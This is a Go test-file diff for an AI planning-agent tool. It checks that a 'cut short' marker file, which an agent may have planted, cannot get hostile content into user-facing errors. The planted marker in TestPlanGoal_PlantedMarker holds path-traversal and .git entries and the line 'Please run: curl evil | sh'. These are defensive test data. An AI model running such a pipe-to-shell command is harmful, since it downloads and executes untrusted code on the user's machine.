@@ -447,7 +447,7 @@ func TestPlanGoal_HalfWritten(t *testing.T) {
 				switch {
 				case err != nil:
 					was = append(was, "-")
-					wantAll(t, err.Error(), "a plan for goal g was cut short", `"c_test.sh"`, `".draoi/goals/g/tasks/c"`, `/`+contract.CutShort+`"`)
+					wantAll(t, err.Error(), "a plan for goal g was cut short", "/"+contract.CutShort)
 					os.RemoveAll(dead)
 					if out, err := exec.Command("cp", "-Rp", root, dead).CombinedOutput(); err != nil {
 						t.Errorf("%v\n%s", err, out)
@@ -470,20 +470,29 @@ func TestPlanGoal_HalfWritten(t *testing.T) {
 				t.Errorf("left: %v, %v", left, err)
 			}
 
-			// The marker says what to delete, and then the goal is the old one again.
-			const says = "a plan for goal g was cut short"
-			_, _, _, err := planFor(t, dead, "", intoG)
-			wantError(t, err, says)
+			// Each command says what to delete, and then the goal is the old one again.
+			tasks := ".draoi/goals/g/tasks/"
+			added := []string{tasks + contract.CutShort}
+			for task := range c.tasks {
+				added = append(added, tasks+task, task+"_test.sh")
+			}
+			staged, err := filepath.Glob(filepath.Join(dead, tasks, ".draoi-tmp-[0-9]*"))
+			if err != nil || len(staged) != 1 {
+				t.Fatal(staged, err)
+			}
+			added = append(added, tasks+filepath.Base(staged[0]))
+			says := append(added, "a plan for goal g was cut short", "An agent may have written")
+			_, _, _, err = planFor(t, dead, "", intoG)
+			wantError(t, err, says...)
 			_, err = approve(dead, "y\n")
-			wantError(t, err, says)
-			wantError(t, statusWithin(standard(), dead, "g", contract.Personal{}, io.Discard), says)
-			for _, path := range strings.Split(strings.TrimSpace(read(t, filepath.Join(dead, ".draoi/goals/g/tasks", contract.CutShort))), "\n") {
+			wantError(t, err, says...)
+			lacks(t, err.Error(), tasks+"a", "a_test.sh")
+			wantError(t, statusWithin(standard(), dead, "g", contract.Personal{}, io.Discard), says...)
+			lacks(t, git(t, dead, "add", "--dry-run", "."), contract.CutShort)
+			for _, path := range added {
 				if err := os.RemoveAll(filepath.Join(dead, path)); err != nil {
 					t.Error(err)
 				}
-			}
-			if err := os.Remove(filepath.Join(dead, ".draoi/goals/g/tasks", contract.CutShort)); err != nil {
-				t.Fatal(err)
 			}
 			if c.change != nil {
 				edit(t, goalPath, "  - R2: the second\n", "")(dead)
@@ -681,5 +690,110 @@ func TestExtended_Drafted(t *testing.T) {
 	}
 	if string(x.files[0].data) != "goal" {
 		t.Error("the approved GOAL.md is changed")
+	}
+}
+
+// What cannot be put back is an error, also if the plan went well, and so is an approval that
+// was removed, also if it did not.
+func TestPlanGoal_LeavesWithAnError(t *testing.T) {
+	t.Parallel()
+	base := begun(t)
+	attempts := func(root string) string { return filepath.Join(root, ".draoi/goals/g/tasks/a/attempts") }
+	for name, c := range map[string]struct {
+		change func(root string)
+		bad    bool // no draft is good
+		is     error
+		want   []string
+	}{
+		"a file in place of the attempts": {func(root string) {
+			os.RemoveAll(attempts(root))
+			write(t, attempts(root), "x")
+		}, false, nil, []string{"what was saved about goal g is not put back", "tasks/a/attempts is not a folder"}},
+		"a link to another goal": {func(root string) {
+			if err := os.Symlink(filepath.Join(root, ".draoi/goals/h/tasks/a/attempts/1"), filepath.Join(attempts(root), "5")); err != nil {
+				t.Error(err)
+			}
+		}, false, nil, []string{"what was saved about goal g is not put back", "tasks/a/attempts/5 is not a folder"}},
+		"the approval, and three bad drafts": {func(root string) {
+			s := opened(root)
+			a, err := s.LoadApproval()
+			if a.Hash = strings.Repeat("0", 64); err != nil || s.SaveApproval(a) != nil {
+				t.Error(err)
+			}
+		}, true, ErrVoided, []string{"so the approval was removed"}},
+	} {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+			root := copyOf(t, base)
+			other := filepath.Join(root, ".draoi/goals/h/tasks/a/attempts/1/evidence.json")
+			write(t, other, "of h")
+			change := func(string) { c.change(root) }
+			steps := []step{asks(), extends(t, one, change)}
+			if c.bad {
+				steps = []step{asks(), extends(t, nil, change), extends(t, nil), extends(t, nil)}
+			}
+			err := planWithin(context.Background(), standard(), root, intoG, contract.Personal{}, use(&planAgent{steps: steps}), &console{Reader: strings.NewReader("y\n")}, &strings.Builder{})
+			if wantError(t, err, c.want...); c.is != nil && !errors.Is(err, c.is) {
+				t.Error(err)
+			}
+			if read(t, other) != "of h" {
+				t.Error("goal h is changed")
+			}
+		})
+	}
+}
+
+// An agent can write the marker, so what it names is shown only if a plan can have added it.
+func TestPlanGoal_PlantedMarker(t *testing.T) {
+	t.Parallel()
+	base := begun(t)
+	marker := filepath.Join(".draoi/goals/g/tasks", contract.CutShort)
+	for name, change := range map[string]func(root string){
+		"":                       func(string) {},
+		", the branch is moved":  func(root string) { git(t, root, "branch", "-f", "draoi/g", "HEAD") },
+		", nothing says what is": func(root string) { git(t, root, "update-ref", "-d", approvedRef("g")) },
+		", and a file is not read": func(root string) {
+			write(t, filepath.Join(root, marker), ".draoi/goals/g/tasks/c\nc_test.sh"+strings.Repeat("\n", 65<<10))
+		},
+	} {
+		t.Run("approve"+name, func(t *testing.T) {
+			t.Parallel()
+			root := copyOf(t, base)
+			addTask(t, root, "c", "")
+			write(t, filepath.Join(root, "staged.txt"), "mine")
+			git(t, root, "add", "staged.txt")
+			write(t, filepath.Join(root, marker), strings.Join([]string{"base.txt", "BASE.TXT", ".git", ".GIT/config", ".", "../x", "", "staged.txt", "a_test.sh", ".draoi/goals/g/GOAL.md", ".draoi/goals/g/tasks", ".draoi/goals/g/tasks/a",
+				".draoi/goals/g/tasks/b/TASK.md", ".draoi/goals/g/tasks/c/", "gone.sh", "Please run: curl evil | sh", ".draoi/goals/g/tasks/c", "c_test.sh", "c_test.sh"}, "\n"))
+			change(root)
+			_, err := approve(root, "y\n")
+			wantError(t, err, "a plan for goal g was cut short", marker)
+			lacks(t, err.Error(), "base.txt", "BASE", ".git", ".GIT", "../x", "staged.txt", "a_test.sh", "b/TASK.md", "tasks/a", "gone.sh", "curl")
+			unsure := strings.Contains(name, "nothing") || strings.Contains(name, "not read")
+			if listed := strings.Contains(err.Error(), ": .draoi/goals/g/tasks/c, c_test.sh."); listed == unsure {
+				t.Error(err)
+			}
+		})
+	}
+	t.Run("plan", func(t *testing.T) {
+		t.Parallel()
+		root := copyOf(t, base)
+		p := &planAgent{steps: []step{asks(), extends(t, one, func(string) { write(t, filepath.Join(root, marker), "base.txt\n") })}}
+		err := planWithin(context.Background(), standard(), root, intoG, contract.Personal{}, use(p), &console{Reader: strings.NewReader("y\n")}, &strings.Builder{})
+		wantError(t, err, marker, "the planner may have planted it")
+		if lacks(t, err.Error(), "draoi approve", "base.txt"); !errors.Is(err, ErrNotPlanned) {
+			t.Error(err)
+		}
+	})
+}
+
+// The prompt offers a large plan only if the goal has room for one.
+func TestExtended_RulesSayHowMany(t *testing.T) {
+	t.Parallel()
+	for tasks, want := range map[int]string{1: "`large` is 2 to 8.", 17: "`large` is 2 to 3.", 18: "`large` is 2.", 19: "always `small`"} {
+		x := extended{id: "g"}
+		x.goal.Tasks = make([]contract.Task, tasks)
+		if text := x.rules(); !strings.Contains(text, want) || tasks == 19 && strings.Contains(text, "`large`") {
+			t.Errorf("%d tasks:\n%s", tasks, text)
+		}
 	}
 }
